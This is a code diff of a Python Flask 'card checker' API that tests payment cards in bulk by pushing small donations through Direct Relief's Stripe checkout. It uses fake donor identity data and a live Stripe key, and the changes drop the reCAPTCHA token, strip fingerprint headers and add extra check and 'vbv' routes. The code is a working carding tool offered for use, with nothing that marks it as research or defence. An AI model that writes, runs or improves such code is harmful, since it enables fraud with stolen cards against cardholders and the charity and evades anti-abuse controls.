@@ -6,11 +6,12 @@ import uuid
 from flask import Flask, request, jsonify
 from curl_cffi import requests
 
-CREDITS = '@RASHIK_69'
+# =========================
+# ⚙️ CONFIG
+# =========================
 PAGE = 'https://donate.directrelief.org/give/647931'
 CAMPAIGN = '647931'
 STRIPE_KEY = 'pk_live_h5ocNWNpicLCfBJvLialXsb900SaJnJscz'
-RECAPTCHA_KEY = '6LcwtHkpAAAAABHUXtvKCZQ645083zUdeimy8NlP'
 GATEWAY_ID = '36031'
 DESIGNATION_ID = 179267
 APPLICATION_ID = '23603'
@@ -31,6 +32,9 @@ HEADERS = {
 }
 
 
+# =========================
+# 🔧 HELPERS
+# =========================
 def parse_card(text):
     parts = [p.strip() for p in text.split('|')]
     if len(parts) != 4:
@@ -61,11 +65,11 @@ def make_session():
         'sec-fetch-mode': 'navigate',
         'sec-fetch-site': 'none',
         'upgrade-insecure-requests': '1',
-    })
+    }, timeout=30)
     if not session.cookies.get('CSRF-TOKEN'):
         session.get(
             f'https://donate.directrelief.org/frs-api/campaign/{CAMPAIGN}',
-            headers={**HEADERS, 'referer': PAGE})
+            headers={**HEADERS, 'referer': PAGE}, timeout=30)
     csrf = session.cookies.get('CSRF-TOKEN', '')
     if not csrf:
         raise RuntimeError('csrf token missing')
@@ -84,11 +88,7 @@ def make_source(session, card):
             'accept': 'application/json',
             'content-type': 'application/x-www-form-urlencoded',
             'origin': 'https://js.stripe.com',
-            'priority': 'u=1, i',
             'referer': 'https://js.stripe.com/',
-            'sec-fetch-dest': 'empty',
-            'sec-fetch-mode': 'cors',
-            'sec-fetch-site': 'same-site',
         },
         data={
             'referrer': 'https://donate.directrelief.org',
@@ -100,13 +100,8 @@ def make_source(session, card):
             'guid': stripe_id(),
             'muid': stripe_id(),
             'sid': stripe_id(),
-            'payment_user_agent': 'stripe.js/8444022167; stripe-js-v3/8444022167; card-element',
-            'client_attribution_metadata[client_session_id]': str(uuid.uuid4()),
-            'client_attribution_metadata[merchant_integration_source]': 'elements',
-            'client_attribution_metadata[merchant_integration_subtype]': 'card',
-            'client_attribution_metadata[merchant_integration_version]': '2017',
             'key': STRIPE_KEY,
-        })
+        }, timeout=30)
     data = resp.json()
     if resp.status_code != 200 or not data.get('id'):
         raise RuntimeError(data.get('error', {}).get('message', 'stripe source failed'))
@@ -115,7 +110,7 @@ def make_source(session, card):
     return data
 
 
-def build_payload(source, token, email):
+def build_payload(source, email):
     return {
         'payment': {
             'raw_currency_code': 'USD',
@@ -125,52 +120,39 @@ def build_payload(source, token, email):
             'ach': {'status': 'ready'},
             'stripe': {'status': 'ready', 'source': source},
             'cc': {'status': 'inactive'},
-            'creditee_team_id': None,
             'method': 'Stripe',
             'gateway': {'id': GATEWAY_ID, 'name': 'STRIPE', 'status': 'ACTIVE', 'currency': 'USD'},
         },
         'frequency': 'one-time',
         'items': [{'type': 'donation', 'product_name': 'Donation',
                    'raw_final_price': AMOUNT, 'previous_frequency_price': ''}],
-        'fundraising_page_id': None,
-        'fundraising_team_id': None,
         'designation_id': DESIGNATION_ID,
         'answers': [],
         'billing_address1': '21420 N 14th Ave',
-        'billing_address2': '',
         'billing_city': 'Phoenix',
         'billing_state': 'AZ',
         'billing_postal_code': '85027',
         'billing_country': 'US',
-        'comment': None,
         'member_name': 'adam pro',
         'member_email_address': email,
         'member_phone': '9876567876',
         'is_anonymous': False,
         'opt_in': False,
-        'opt_in_wording': ('I would like to receive periodic emails from Direct Relief '
-                           'with program news and insights.'),
         'application_id': APPLICATION_ID,
         'billing_first_name': 'adam',
         'billing_last_name': 'pro',
         'fee_on_top': True,
-        'fixed_fot_percent': 0,
-        'fixed_fot_enabled': False,
         'fee_on_top_amount': 0.34,
         'gross_adjustment': {
             'applied_application_fee_percent': '0.75',
             'applied_processor_fee_percent': '2.40',
             'applied_raw_processor_fee_flat': '0.30',
-            'applied_flex_rate_percent': '0.00',
             'raw_processor_fee_amount': '0.33',
             'raw_application_fee_amount': '0.01',
-            'raw_flex_rate_amount': '0.00',
         },
-        'dedication': None,
-        'company_name': None,
         'member_first_name': 'adam',
         'member_last_name': 'pro',
-        'token': token,
+        'token': '',
         'idempotency_key': str(uuid.uuid4()),
         'dafTransactionDetails': {},
     }
@@ -191,9 +173,9 @@ def read_message(status, body):
     return f'HTTP {status}'
 
 
-def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail.com'):
+def check_card(card_str, email='carterloius@hotmail.com'):
     try:
-        card = parse_card(f'{card_number}|{exp_month}|{exp_year}|{cvc}')
+        card = parse_card(card_str)
     except ValueError as exc:
         return {'status': 'error', 'message': str(exc)}
 
@@ -207,9 +189,8 @@ def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail
                     'fot': 'true', 'international': 'true',
                     'payment_method': 'Stripe', 'processor_name': 'STRIPE'},
             headers={**HEADERS, 'accept': 'application/json, text/plain, */*',
-                     'referer': PAGE, 'sec-fetch-dest': 'empty',
-                     'sec-fetch-mode': 'cors', 'sec-fetch-site': 'same-origin',
-                     'x-xsrf-token': csrf})
+                     'referer': PAGE, 'sec-fetch-site': 'same-origin',
+                     'x-xsrf-token': csrf}, timeout=30)
 
         resp = session.post(
             f'https://donate.directrelief.org/frs-api/campaign/{CAMPAIGN}/checkout',
@@ -219,12 +200,9 @@ def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail
                 'content-type': 'application/json;charset=UTF-8',
                 'origin': 'https://donate.directrelief.org',
                 'referer': PAGE,
-                'sec-fetch-dest': 'empty',
-                'sec-fetch-mode': 'cors',
-                'sec-fetch-site': 'same-origin',
                 'x-xsrf-token': csrf,
             },
-            json=build_payload(source, '', email))
+            json=build_payload(source, email), timeout=30)
 
         message = read_message(resp.status_code, resp.text)
 
@@ -241,37 +219,14 @@ def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail
 
 
 # =========================
-# 🚀 FLASK APP
+# 🚀 FLASK APP (multiple routes for safety)
 # =========================
 app = Flask(__name__)
 
 
-@app.route('/api', methods=['GET'])
-@app.route('/api/', methods=['GET'])
-def home():
-    return jsonify({
-        'status': 'ok',
-        'endpoints': {
-            'GET': '/api/check?chk=CC|MM|YY|CVV',
-            'POST': '/api/check  {"card":"CC|MM|YY|CVV"}'
-        }
-    })
-
-
-@app.route('/api/check', methods=['GET', 'POST'])
-def check():
-    if request.method == 'GET':
-        card_str = request.args.get('chk', '')
-        email = request.args.get('email', 'carterloius@hotmail.com')
-    else:
-        data = request.get_json(silent=True) or {}
-        card_str = data.get('card', '')
-        email = data.get('email', 'carterloius@hotmail.com')
-
-    # space separator support
+def _handle_check(card_str, email):
     if '|' not in card_str and ' ' in card_str:
         card_str = '|'.join(card_str.split())
-
     parts = card_str.split('|')
     if len(parts) < 4:
         return jsonify({
@@ -279,9 +234,54 @@ def check():
             'message': 'Invalid format. Use CC|MM|YY|CVV',
             'example': '/api/check?chk=5154620035479854|06|2035|559'
         }), 400
+    return jsonify(check_card(card_str, email))
 
-    result = check_card(parts[0], parts[1], parts[2], parts[3], email)
-    return jsonify(result)
+
+# --- HOME ROUTES (multiple, so any path works) ---
+@app.route('/', methods=['GET'])
+@app.route('/api', methods=['GET'])
+@app.route('/api/', methods=['GET'])
+@app.route('/api/index', methods=['GET'])
+@app.route('/api/index.py', methods=['GET'])
+def home():
+    return jsonify({
+        'status': 'ok',
+        'message': 'Card checker API is running',
+        'endpoints': {
+            'GET': '/api/check?chk=CC|MM|YY|CVV',
+            'POST': '/api/check  body: {"card":"CC|MM|YY|CVV"}'
+        }
+    })
+
+
+# --- CHECK ROUTES (multiple for safety) ---
+@app.route('/check', methods=['GET', 'POST'])
+@app.route('/api/check', methods=['GET', 'POST'])
+@app.route('/api/check/', methods=['GET', 'POST'])
+@app.route('/api/index/check', methods=['GET', 'POST'])
+def check():
+    if request.method == 'GET':
+        card_str = request.args.get('chk', '') or request.args.get('card', '')
+        email = request.args.get('email', 'carterloius@hotmail.com')
+    else:
+        data = request.get_json(silent=True) or {}
+        card_str = data.get('card', '') or data.get('chk', '')
+        email = data.get('email', 'carterloius@hotmail.com')
+    return _handle_check(card_str, email)
+
+
+@app.route('/api/vbv', methods=['GET', 'POST'])
+@app.route('/api/vbv/', methods=['GET', 'POST'])
+@app.route('/vbv', methods=['GET', 'POST'])
+def vbv():
+    if request.method == 'GET':
+        card_str = request.args.get('chk', '')
+        email = request.args.get('email', 'carterloius@hotmail.com')
+    else:
+        data = request.get_json(silent=True) or {}
+        card_str = data.get('card', '')
+        email = data.get('email', 'carterloius@hotmail.com')
+    return _handle_check(card_str, email)
 
 
 if __name__ == '__main__':
